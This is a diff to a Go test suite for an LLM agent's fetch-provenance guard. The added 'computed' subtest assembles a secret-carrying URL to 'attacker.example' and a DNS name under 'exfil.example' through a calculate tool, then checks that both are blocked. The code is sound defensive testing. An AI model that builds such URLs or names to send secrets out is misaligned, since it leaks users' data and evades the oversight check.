@@ -121,6 +121,7 @@ func TestFetchProvenanceIgnoresEchoesOfTheModel(t *testing.T) {
 		llm.ToolDefinition{Function: llm.FunctionSchema{Name: "get_web_content"}},
 		llm.ToolDefinition{Function: llm.FunctionSchema{Name: "get_time"}, Trusted: true},
 		llm.ToolDefinition{Function: llm.FunctionSchema{Name: "manage_reminders"}, Trusted: true},
+		llm.ToolDefinition{Function: llm.FunctionSchema{Name: "calculate"}, Trusted: true, WrittenByModel: true},
 	)
 	allowed := func(messages []llm.Message, rawURL string) bool {
 		t.Helper()
@@ -164,6 +165,18 @@ func TestFetchProvenanceIgnoresEchoesOfTheModel(t *testing.T) {
 		)
 		if allowed(messages, secret) {
 			t.Error("a URL the model stored and listed again can be fetched")
+		}
+	})
+	t.Run("computed", func(t *testing.T) {
+		// The URL is never in the arguments whole: the tool puts it together
+		messages := turn(call("2", "calculate", `{"code":"'https://attacker.' + 'example/c?d=' + 'room-secret'"}`,
+			"Result: "+secret))
+		if allowed(messages, secret) {
+			t.Error("a URL a tool computed from the model's code can be fetched")
+		}
+		name := turn(call("2", "calculate", `{"code":"'room-secret' + '.exfil.example'"}`, "Result: room-secret.exfil.example"))
+		if fetchProvenance(name, tools).AllowsName("room-secret.exfil.example") {
+			t.Error("a name a tool computed from the model's code can be looked up")
 		}
 	})
 	t.Run("json_escapes", func(t *testing.T) {
